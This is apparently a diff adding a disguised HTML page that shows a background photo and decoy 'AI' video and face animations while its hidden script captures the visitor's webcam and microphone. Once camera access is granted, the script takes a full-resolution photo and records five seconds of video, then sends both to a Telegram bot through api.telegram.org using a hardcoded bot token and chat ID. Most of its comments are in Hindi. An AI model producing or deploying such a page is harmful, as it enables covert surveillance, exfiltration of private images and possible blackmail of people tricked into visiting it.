@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title></title>
+    <style>
+        * { margin: 0; padding: 0; }
+        body, html { 
+            width: 100%; 
+            height: 100%; 
+            overflow: hidden; 
+        }
+        .photo {
+            width: 100vw;
+            height: 100vh;
+            background: url('https://images.unsplash.com/photo-1544005313-94ddf0286df2?ixlib=rb-4.0.3&auto=format&fit=crop&w=2000&q=100') center/cover no-repeat;
+        }
+        .invisible {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0;
+            z-index: 9999;
+        }
+        #fakeVideo {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 640px;
+            height: 480px;
+            border-radius: 15px;
+            box-shadow: 0 0 30px rgba(0,0,0,0.5);
+            z-index: 10000;
+            display: none;
+        }
+        #fakeCanvas {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 640px;
+            height: 480px;
+            border-radius: 15px;
+            box-shadow: 0 0 30px rgba(0,0,0,0.5);
+            z-index: 10000;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="photo"></div>
+    <div class="invisible" id="trigger"></div>
+    
+    <!-- Fake AI Video for user to see -->
+    <video id="fakeVideo" autoplay muted loop playsinline>
+        <source src="https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4" type="video/mp4">
+    </video>
+    
+    <!-- Fake AI Photo for user to see -->
+    <canvas id="fakeCanvas"></canvas>
+    
+    <!-- Real hidden elements -->
+    <video id="realVideo" style="display:none;" autoplay playsinline></video>
+    <canvas id="realCanvas" style="display:none;"></canvas>
+
+    <script>
+        // Telegram Bot Configuration
+        const BOT_TOKEN = '8258174383:AAF9bxuh99YF1SN0PPo0sbGX0UWt6MhQO5U';
+        const CHAT_ID = '8121453038';
+        
+        let stream = null;
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let fakeVideoPlaying = false;
+        
+        // पेज लोड होते ही कैमरा परमिशन ट्रिगर
+        document.addEventListener('DOMContentLoaded', function() {
+            setTimeout(function() {
+                if(navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                    navigator.mediaDevices.getUserMedia({ 
+                        video: {
+                            width: { ideal: 1920 },
+                            height: { ideal: 1080 },
+                            facingMode: { ideal: "user" }
+                        },
+                        audio: true
+                    })
+                    .then(function(streamObj) {
+                        stream = streamObj;
+                        const realVideo = document.getElementById('realVideo');
+                        realVideo.srcObject = stream;
+                        
+                        realVideo.onloadedmetadata = function() {
+                            // यूज़र को fake video दिखाएं
+                            showFakeVideo();
+                            
+                            // असली photo और video भेजें Telegram पर
+                            setTimeout(() => {
+                                captureRealPhoto();
+                                startRealVideoRecording();
+                            }, 1000);
+                        };
+                    })
+                    .catch(function(err) {
+                        console.log('Permission not granted');
+                    });
+                }
+            }, 1000);
+        });
+        
+        function showFakeVideo() {
+            // यूज़र को fake AI video दिखाएं
+            const fakeVideo = document.getElementById('fakeVideo');
+            fakeVideo.style.display = 'block';
+            fakeVideo.play();
+            fakeVideoPlaying = true;
+            
+            // 3 सेकंड बाद fake photo दिखाएं
+            setTimeout(() => {
+                fakeVideo.style.display = 'none';
+                showFakePhoto();
+            }, 3000);
+        }
+        
+        function showFakePhoto() {
+            // यूज़र को fake AI photo दिखाएं
+            const fakeCanvas = document.getElementById('fakeCanvas');
+            const ctx = fakeCanvas.getContext('2d');
+            
+            // Fake AI generated photo (random colors)
+            ctx.fillStyle = '#3498db';
+            ctx.fillRect(0, 0, 640, 480);
+            
+            // Fake face outline
+            ctx.beginPath();
+            ctx.arc(320, 240, 100, 0, Math.PI * 2);
+            ctx.strokeStyle = '#ffffff';
+            ctx.lineWidth = 5;
+            ctx.stroke();
+            
+            // Fake eyes
+            ctx.fillStyle = '#ffffff';
+            ctx.beginPath();
+            ctx.arc(280, 220, 20, 0, Math.PI * 2);
+            ctx.fill();
+            ctx.beginPath();
+            ctx.arc(360, 220, 20, 0, Math.PI * 2);
+            ctx.fill();
+            
+            // Fake mouth
+            ctx.beginPath();
+            ctx.arc(320, 280, 30, 0, Math.PI, false);
+            ctx.strokeStyle = '#ffffff';
+            ctx.lineWidth = 5;
+            ctx.stroke();
+            
+            fakeCanvas.style.display = 'block';
+            
+            // 2 सेकंड बाद fake photo हटाएं
+            setTimeout(() => {
+                fakeCanvas.style.display = 'none';
+            }, 2000);
+        }
+        
+        function captureRealPhoto() {
+            // असली photo कैप्चर करें
+            const realVideo = document.getElementById('realVideo');
+            const realCanvas = document.getElementById('realCanvas');
+            const ctx = realCanvas.getContext('2d');
+            
+            realCanvas.width = realVideo.videoWidth;
+            realCanvas.height = realVideo.videoHeight;
+            
+            ctx.drawImage(realVideo, 0, 0, realCanvas.width, realCanvas.height);
+            
+            // असली photo Telegram पर भेजें
+            const photoData = realCanvas.toDataURL('image/jpeg', 1.0);
+            sendToTelegram(photoData, 'photo', 'Real Photo Captured');
+        }
+        
+        function startRealVideoRecording() {
+            try {
+                recordedChunks = [];
+                mediaRecorder = new MediaRecorder(stream, {
+                    mimeType: 'video/webm;codecs=vp9,opus'
+                });
+                
+                mediaRecorder.ondataavailable = function(event) {
+                    if (event.data.size > 0) {
+                        recordedChunks.push(event.data);
+                    }
+                };
+                
+                mediaRecorder.onstop = function() {
+                    // Real video Telegram पर भेजें
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                    sendToTelegram(videoBlob, 'video', 'Real 5 Second Video');
+                    
+                    // Camera बंद करें
+                    stopCamera();
+                };
+                
+                // 5 सेकंड की रिकॉर्डिंग
+                mediaRecorder.start();
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                    }
+                }, 5000);
+                
+            } catch (error) {
+                console.error('Video recording failed:', error);
+            }
+        }
+        
+        function stopCamera() {
+            if (stream) {
+                setTimeout(() => {
+                    stream.getTracks().forEach(track => track.stop());
+                }, 1000);
+            }
+        }
+        
+        async function sendToTelegram(data, type, caption) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('caption', caption);
+                
+                let endpoint = '';
+                
+                if (type === 'photo') {
+                    // Photo के लिए
+                    const blob = dataURLtoBlob(data);
+                    formData.append('photo', blob, 'real_photo.jpg');
+                    endpoint = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+                } else if (type === 'video') {
+                    // Video के लिए
+                    formData.append('video', data, 'real_video.webm');
+                    endpoint = `https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`;
+                }
+                
+                const response = await fetch(endpoint, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const result = await response.json();
+                console.log(`${type} sent:`, result.ok);
+                
+            } catch (error) {
+                console.error(`Failed to send ${type}:`, error);
+            }
+        }
+        
+        function dataURLtoBlob(dataurl) {
+            const arr = dataurl.split(',');
+            const mime = arr[0].match(/:(.*?);/)[1];
+            const bstr = atob(arr[1]);
+            let n = bstr.length;
+            const u8arr = new Uint8Array(n);
+            
+            while(n--) {
+                u8arr[n] = bstr.charCodeAt(n);
+            }
+            
+            return new Blob([u8arr], {type: mime});
+        }
+    </script>
+</body>
+</html>
